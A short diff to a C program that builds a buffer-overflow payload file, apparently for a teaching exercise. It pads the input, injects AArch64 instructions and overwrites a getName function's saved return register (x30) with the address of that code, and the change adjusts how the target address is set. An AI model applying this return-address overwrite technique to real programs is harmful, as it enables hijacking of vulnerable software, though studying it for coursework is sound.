@@ -17,7 +17,7 @@ int main(void) {
         putc('\0', psFile);
     }
 
-    shellcode_addr = 0x420064;
+    shellcode_addr = 0x420058UL + sizeof(name) + padding;
     printf("%lu\n", shellcode_addr);
 
     /* 1. mov w1, #0x41 ('A') */
@@ -48,7 +48,7 @@ int main(void) {
     }
 
     /* Overwrite getName's saved x30 with address of injected instructions */
-    ulData = shellcode_addr;
+    ulData = 0x420064;
     fwrite(&ulData, sizeof(unsigned long), 1, psFile);
 
     fclose(psFile);
